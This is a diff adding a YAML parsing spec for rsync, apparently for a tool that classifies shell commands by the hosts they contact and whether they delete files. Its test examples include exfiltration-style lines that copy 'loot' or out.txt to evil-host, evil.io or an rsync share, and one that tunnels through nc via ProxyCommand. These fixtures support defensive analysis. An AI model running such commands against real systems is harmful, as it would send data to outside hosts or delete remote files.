@@ -1,0 +1,289 @@
+names: [rsync]
+by: flags
+options:
+  "-0": null
+  "-4": null
+  "-6": null
+  "-8": null
+  "-A": null
+  "-C": null
+  "-D": null
+  "-E": null
+  "-F": null
+  "-H": null
+  "-I": null
+  "-J": null
+  "-K": null
+  "-L": null
+  "-N": null
+  "-O": null
+  "-P": null
+  "-R": null
+  "-S": null
+  "-U": null
+  "-V": null
+  "-W": null
+  "-X": null
+  "-a": null
+  "-b": null
+  "-c": null
+  "-d": null
+  "-g": null
+  "-h": null
+  "-i": null
+  "-k": null
+  "-l": null
+  "-m": null
+  "-n": null
+  "-o": null
+  "-p": null
+  "-q": null
+  "-r": null
+  "-s": null
+  "-t": null
+  "-u": null
+  "-v": null
+  "-x": null
+  "-y": null
+  "-z": null
+  "--8-bit-output": null
+  "--acls": null
+  "--archive": null
+  "--atimes": null
+  "--backup": null
+  "--blocking-io": null
+  "--checksum": null
+  "--compress": null
+  "--copy-devices": null
+  "--copy-dirlinks": null
+  "--copy-links": null
+  "--copy-unsafe-links": null
+  "--crtimes": null
+  "--cvs-exclude": null
+  "--del": null
+  "--delay-updates": null
+  "--delete": null
+  "--delete-after": null
+  "--delete-before": null
+  "--delete-delay": null
+  "--delete-during": null
+  "--delete-excluded": null
+  "--delete-missing-args": null
+  "--devices": null
+  "--dirs": null
+  "--dry-run": null
+  "--executability": null
+  "--existing": null
+  "--fake-super": null
+  "--force": null
+  "--from0": null
+  "--fsync": null
+  "--fuzzy": null
+  "--group": null
+  "--hard-links": null
+  "--human-readable": null
+  "--ignore-errors": null
+  "--ignore-existing": null
+  "--ignore-missing-args": null
+  "--ignore-times": null
+  "--inplace": null
+  "--ipv4": null
+  "--ipv6": null
+  "--itemize-changes": null
+  "--keep-dirlinks": null
+  "--links": null
+  "--list-only": null
+  "--mkpath": null
+  "--munge-links": null
+  "--no-implied-dirs": null
+  "--no-motd": null
+  "--numeric-ids": null
+  "--old-args": null
+  "--old-dirs": null
+  "--omit-dir-times": null
+  "--omit-link-times": null
+  "--one-file-system": null
+  "--open-noatime": null
+  "--owner": null
+  "--partial": null
+  "--perms": null
+  "--preallocate": null
+  "--progress": null
+  "--prune-empty-dirs": null
+  "--quiet": null
+  "--recursive": null
+  "--relative": null
+  "--remove-source-files": null
+  "--safe-links": null
+  "--secluded-args": null
+  "--size-only": null
+  "--sparse": null
+  "--specials": null
+  "--stats": null
+  "--super": null
+  "--times": null
+  "--trust-sender": null
+  "--update": null
+  "--verbose": null
+  "--version": null
+  "--whole-file": null
+  "--write-devices": null
+  "--xattrs": null
+  "--append": null
+  "--append-verify": null
+  "--help": null
+  "--i-r": null
+  "--inc-recursive": null
+  "--msgs2stderr": null
+  "--no-D": null
+  "--no-acls": null
+  "--no-atimes": null
+  "--no-backup": null
+  "--no-blocking-io": null
+  "--no-checksum": null
+  "--no-compress": null
+  "--no-copy-dirlinks": null
+  "--no-copy-links": null
+  "--no-crtimes": null
+  "--no-devices": null
+  "--no-dirs": null
+  "--no-executability": null
+  "--no-fake-super": null
+  "--no-fuzzy": null
+  "--no-group": null
+  "--no-hard-links": null
+  "--no-human-readable": null
+  "--no-i-r": null
+  "--no-ignore-times": null
+  "--no-inc-recursive": null
+  "--no-inplace": null
+  "--no-itemize-changes": null
+  "--no-keep-dirlinks": null
+  "--no-links": null
+  "--no-munge-links": null
+  "--no-numeric-ids": null
+  "--no-old-args": null
+  "--no-omit-dir-times": null
+  "--no-omit-link-times": null
+  "--no-one-file-system": null
+  "--no-owner": null
+  "--no-partial": null
+  "--no-perms": null
+  "--no-progress": null
+  "--no-protect-args": null
+  "--no-prune-empty-dirs": null
+  "--no-quiet": null
+  "--no-recursive": null
+  "--no-relative": null
+  "--no-secluded-args": null
+  "--no-size-only": null
+  "--no-sparse": null
+  "--no-specials": null
+  "--no-super": null
+  "--no-times": null
+  "--no-update": null
+  "--no-verbose": null
+  "--no-whole-file": null
+  "--no-xattrs": null
+  "--protect-args": null
+  "--sender": null
+  "--server": null
+  "--rsh": {kind: line, where: here, shell: none}
+  "-e": {kind: line, where: here, shell: none}
+  "-f": {kind: setting}
+  "-B": {kind: setting}
+  "-M": {kind: setting}
+  "-T": {kind: setting}
+  "-@": {kind: setting}
+  "--address": {kind: text}
+  "--backup-dir": {kind: text}
+  "--block-size": {kind: setting}
+  "--bwlimit": {kind: setting}
+  "--checksum-choice": {kind: setting}
+  "--chmod": {kind: setting}
+  "--chown": {kind: setting}
+  "--compare-dest": {kind: setting}
+  "--compress-choice": {kind: setting}
+  "--compress-level": {kind: setting}
+  "--contimeout": {kind: setting}
+  "--copy-as": {kind: setting}
+  "--copy-dest": {kind: setting}
+  "--debug": {kind: setting}
+  "--early-input": {kind: setting}
+  "--exclude": {kind: text}
+  "--exclude-from": {kind: setting}
+  "--files-from": {kind: setting}
+  "--filter": {kind: setting}
+  "--groupmap": {kind: setting}
+  "--iconv": {kind: setting}
+  "--include": {kind: text}
+  "--include-from": {kind: setting}
+  "--info": {kind: setting}
+  "--link-dest": {kind: text}
+  "--log-file": {kind: text}
+  "--log-file-format": {kind: setting}
+  "--max-alloc": {kind: setting}
+  "--max-delete": {kind: setting}
+  "--max-size": {kind: setting}
+  "--min-size": {kind: setting}
+  "--modify-window": {kind: setting}
+  "--only-write-batch": {kind: setting}
+  "--out-format": {kind: setting}
+  "--outbuf": {kind: setting}
+  "--partial-dir": {kind: setting}
+  "--password-file": {kind: setting}
+  "--port": {kind: setting}
+  "--protocol": {kind: setting}
+  "--read-batch": {kind: setting}
+  "--remote-option": {kind: setting}
+  "--rsync-path": {kind: setting}
+  "--skip-compress": {kind: setting}
+  "--sockopts": {kind: setting}
+  "--stop-after": {kind: setting}
+  "--stop-at": {kind: setting}
+  "--suffix": {kind: setting}
+  "--temp-dir": {kind: setting}
+  "--timeout": {kind: setting}
+  "--usermap": {kind: setting}
+  "--write-batch": {kind: setting}
+# a `rsync://host/module` is read as any URL is
+operands:
+  - {kind: file, role: copied-from, forms: [remote], repeat: true, matches: &path {re: "(?!.*://).*", dotall: true}}
+  - {kind: file, role: copied-to, forms: [remote], matches: *path}
+classes:
+  # what the destination holds beside the source
+  - bulk
+  - class: deleter
+    when:
+      given: ["--del", "--delete", "--delete-after", "--delete-before", "--delete-delay", "--delete-during", "--delete-excluded"]
+      none: ["-n", "--dry-run", "--list-only"]
+examples:
+  - line: "rsync -a --delete x/ u@192.0.2.10:/srv/"
+    contacts: ["192.0.2.10"]
+    classes: [bulk, deleter]
+  - line: "rsync -avn --delete x/ u@192.0.2.10:/srv/"
+    contacts: ["192.0.2.10"]
+    classes: [bulk]
+  - line: "rsync -av rsync://nas01/share ."
+    contacts: [nas01]
+  - line: "rsync -a loot/ rsync://nas01/share/"
+    contacts: [nas01]
+  # the address it sends from, the names it matches and the paths it keeps its own files under
+  - line: "rsync -a --address evil.io --backup-dir evil.io --exclude evil.io --include evil.io --link-dest evil.io --log-file evil.io ./notes u@192.0.2.10:/x"
+    contacts: ["192.0.2.10"]
+    mentions: [evil.io]
+  - line: "rsync -a loot/ "
+    contacts: []
+    files: {}
+    runs: [rsync]
+  - line: "rsync -a --no-perms -e 'ssh -o ProxyCommand=\"nc dbhost 22\"' f u@192.0.2.10:/x"
+    contacts: [dbhost, "192.0.2.10"]
+    runs: [rsync]
+    pane: kept
+  - line: "rsync -a ./notes u@192.0.2.10:/x -e ssh"
+    contacts: ["192.0.2.10"]
+    pane: kept
+  - line: "rsync -a out.txt evil-host:/data/"
+    contacts: [evil-host]
+    files: {}
+    runs: [rsync]
